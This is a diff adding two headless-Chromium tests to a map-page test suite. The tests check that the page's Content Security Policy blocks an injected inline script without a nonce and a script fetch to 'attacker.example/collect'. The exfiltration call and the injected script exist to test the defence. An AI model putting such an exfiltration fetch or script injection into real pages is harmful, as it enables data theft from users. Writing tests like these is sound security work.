@@ -1034,4 +1034,57 @@ describe('the map pages in a headless Chromium', () => {
     },
     PAGE_TIMEOUT_MS
   );
+
+  it(
+    'an inline script without the page nonce does not run, and the map still draws',
+    async () => {
+      const injected = '<script>window.__injected = true;</script>';
+      const html = flatSurfaceHtml().replace('<body>', `<body>${injected}`);
+      const page = await browser.open({
+        html,
+        url: mapPageBaseUrl(),
+        tileJsonUrls: tileJsonUrls(),
+      });
+      try {
+        await page.evaluate(HELPERS);
+        await page.evaluate('window.__waitForMap(30000)');
+        await page.evaluate(`window.__settle('first draw')`);
+        const injectedRan = await page.evaluate<boolean>('window.__injected === true');
+
+        expect(injectedRan).toBe(false);
+      } finally {
+        await page.close();
+      }
+    },
+    PAGE_TIMEOUT_MS
+  );
+
+  it(
+    'a page script cannot fetch from an address outside the policy',
+    async () => {
+      const page = await browser.open({
+        html: flatSurfaceHtml(),
+        url: mapPageBaseUrl(),
+        tileJsonUrls: tileJsonUrls(),
+        afterRenderer:
+          "fetch('https://attacker.example/collect?d=1')" +
+          ".then(function () { window.__exfil = 'sent'; }," +
+          " function () { window.__exfil = 'blocked'; });",
+      });
+      try {
+        await page.evaluate(HELPERS);
+        await page.evaluate('window.__waitForMap(30000)');
+        await page.evaluate(`window.__settle('first draw')`);
+        const exfil = await page.evaluate<string | null>(`
+          new Promise(function (resolve) {
+            setTimeout(function () { resolve(window.__exfil ?? null); }, 500);
+          })`);
+
+        expect(exfil).toBe('blocked');
+      } finally {
+        await page.close();
+      }
+    },
+    PAGE_TIMEOUT_MS
+  );
 });
